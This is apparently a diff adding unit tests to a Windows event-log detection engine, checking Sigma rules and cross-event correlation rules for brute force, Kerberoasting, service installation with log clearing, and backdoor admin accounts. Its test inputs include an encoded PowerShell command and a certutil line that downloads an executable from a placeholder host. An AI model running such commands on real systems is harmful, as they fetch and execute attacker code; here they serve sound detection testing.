@@ -461,3 +461,46 @@ test "v030 regex sigma rules detect vssadmin comsvcs powershell and certutil" {
     assert run_sigma_rules(rules.view_of(), [mk_cmd_ev(1u32, "powershell.exe -NoP -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0AA==")]).len() >= 1u64
     assert run_sigma_rules(rules.view_of(), [mk_cmd_ev(1u32, "certutil.exe -urlcache -split -f http://x.test/a.exe a.exe")]).len() >= 1u64
 }
+
+fn mk_corr_ev(rec: u64, eid: u32, ch: str, comp: str, ts: str, data: Vec<KeyValue>) -> EvtxEvent {
+    EvtxEvent {
+        chunk_index: 0u64, file_offset: 0u64, record_id: rec,
+        written_filetime: 0u64, written_time: ts.clone(), provenance: .Allocated,
+        event_id: eid, event_id_qualifiers: "", level: "4",
+        channel: ch.clone(), provider: "Test", computer: comp.clone(),
+        time_created: ts.clone(), time_created_filetime: 0u64,
+        process_id: "1", thread_id: "1", keywords: "", task: "", opcode: "", security_user_id: "",
+        event_data: data.clone(), user_data: [], xml: ""
+    }
+}
+
+test "v040 stateful cross-event correlation rules 001..005" {
+    let evs: Vec<EvtxEvent> = [
+        mk_corr_ev(1u64, 4625u32, "Security", "DC01", "2026-12-30T01:00:01Z", [KeyValue { key: "TargetUserName", value: "alice" }]),
+        mk_corr_ev(2u64, 4625u32, "Security", "DC01", "2026-12-30T01:00:02Z", [KeyValue { key: "TargetUserName", value: "alice" }]),
+        mk_corr_ev(3u64, 4625u32, "Security", "DC01", "2026-12-30T01:00:03Z", [KeyValue { key: "TargetUserName", value: "alice" }]),
+        mk_corr_ev(4u64, 4624u32, "Security", "DC01", "2026-12-30T01:00:04Z", [KeyValue { key: "TargetUserName", value: "alice" }, KeyValue { key: "IpAddress", value: "10.0.0.5" }]),
+        // 2 failures on bob must NOT trigger EVTX-CORR-001
+        mk_corr_ev(5u64, 4625u32, "Security", "DC01", "2026-12-30T01:00:05Z", [KeyValue { key: "TargetUserName", value: "bob" }]),
+        mk_corr_ev(6u64, 4625u32, "Security", "DC01", "2026-12-30T01:00:06Z", [KeyValue { key: "TargetUserName", value: "bob" }]),
+        mk_corr_ev(7u64, 4624u32, "Security", "DC01", "2026-12-30T01:00:07Z", [KeyValue { key: "TargetUserName", value: "bob" }]),
+        // Kerberoast RC4 (non-machine fires, machine $ ignored)
+        mk_corr_ev(8u64, 4769u32, "Security", "DC01", "2026-12-30T01:00:08Z", [KeyValue { key: "TicketEncryptionType", value: "0x17" }, KeyValue { key: "ServiceName", value: "svc_sql" }, KeyValue { key: "TargetUserName", value: "alice" }]),
+        mk_corr_ev(9u64, 4769u32, "Security", "DC01", "2026-12-30T01:00:09Z", [KeyValue { key: "TicketEncryptionType", value: "0x17" }, KeyValue { key: "ServiceName", value: "DC01$" }, KeyValue { key: "TargetUserName", value: "DC01$" }]),
+        // 7045 + 1102 + 4688
+        mk_corr_ev(10u64, 7045u32, "System", "DC01", "2026-12-30T01:00:10Z", [KeyValue { key: "ServiceName", value: "upd" }, KeyValue { key: "ImagePath", value: "C:\\a.exe" }]),
+        mk_corr_ev(11u64, 1102u32, "Security", "DC01", "2026-12-30T01:00:11Z", []),
+        mk_corr_ev(12u64, 4688u32, "Security", "DC01", "2026-12-30T01:00:12Z", [KeyValue { key: "NewProcessName", value: "cmd.exe" }]),
+        // 4720 + 4732
+        mk_corr_ev(13u64, 4720u32, "Security", "DC01", "2026-12-30T01:00:13Z", [KeyValue { key: "TargetUserName", value: "backdoor" }]),
+        mk_corr_ev(14u64, 4732u32, "Security", "DC01", "2026-12-30T01:00:14Z", [KeyValue { key: "TargetUserName", value: "Administrators" }]),
+    ]
+    let corrs = correlate_events(evs.view_of(), [])
+    assert corrs.len() == 5u64
+    let seen1 = for c in corrs { if c.rule_id == "EVTX-CORR-001" { break true } } else { false }
+    let seen2 = for c in corrs { if c.rule_id == "EVTX-CORR-002" { break true } } else { false }
+    let seen3 = for c in corrs { if c.rule_id == "EVTX-CORR-003" { break true } } else { false }
+    let seen4 = for c in corrs { if c.rule_id == "EVTX-CORR-004" { break true } } else { false }
+    let seen5 = for c in corrs { if c.rule_id == "EVTX-CORR-005" { break true } } else { false }
+    assert seen1 && seen2 && seen3 && seen4 && seen5
+}
